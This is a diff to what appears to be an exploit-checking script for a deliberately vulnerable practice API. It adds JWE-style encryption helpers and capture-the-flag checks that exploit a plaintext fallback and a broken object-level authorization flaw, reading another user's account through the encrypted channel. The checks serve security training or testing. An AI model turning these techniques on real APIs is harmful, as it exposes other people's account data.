@@ -119,6 +119,29 @@ check('hyb-jwe-query-confused', async () => {
   return f;
 });
 
+function gk3Seal(obj, serverPem) {
+  const k = crypto.randomBytes(32), iv = crypto.randomBytes(12);
+  const ph = b64u(JSON.stringify({ alg: 'dir', enc: 'A256GCM' }));
+  const c = crypto.createCipheriv('aes-256-gcm', k, iv);
+  c.setAAD(Buffer.from(ph));
+  const ct = Buffer.concat([c.update(JSON.stringify(obj)), c.final()]);
+  return { k, headers: { 'x-key': b64u(crypto.publicEncrypt({ key: serverPem, ...OAEP }, k)), 'x-iv': b64u(iv) }, body: { data: [ph, '', b64u(iv), b64u(ct), b64u(c.getAuthTag())].join('.') } };
+}
+function gk3Open(jwe, k) {
+  const [ph, , iv, ct, tag] = jwe.split('.');
+  const d = crypto.createDecipheriv('aes-256-gcm', k, Buffer.from(iv, 'base64url'));
+  d.setAAD(Buffer.from(ph));
+  d.setAuthTag(Buffer.from(tag, 'base64url'));
+  return JSON.parse(Buffer.concat([d.update(Buffer.from(ct, 'base64url')), d.final()]).toString());
+}
+check('gk-plaintext-fallback', async (x) => flagIn((await req('POST', '/api/gk/v3/accounts/detail', { token: x.tok, body: { accountId: 1003 } })).json));
+check('gk-bola-cifrado', async (x) => {
+  const pem = (await req('GET', '/api/gk/v3/handshake')).json.publicKey;
+  const m = gk3Seal({ accountId: 1002 }, pem);
+  const r = await req('POST', '/api/gk/v3/accounts/detail', { token: x.tok, headers: m.headers, body: m.body });
+  return flagIn(gk3Open(r.json.data, m.k));
+});
+
 // ===== OWASP API Top 10
 check('api1-bola', async (x) => flagIn((await req('GET', '/api/v1/accounts/CA-1002', { token: x.tok })).json));
 check('api2-broken-auth', async () => {
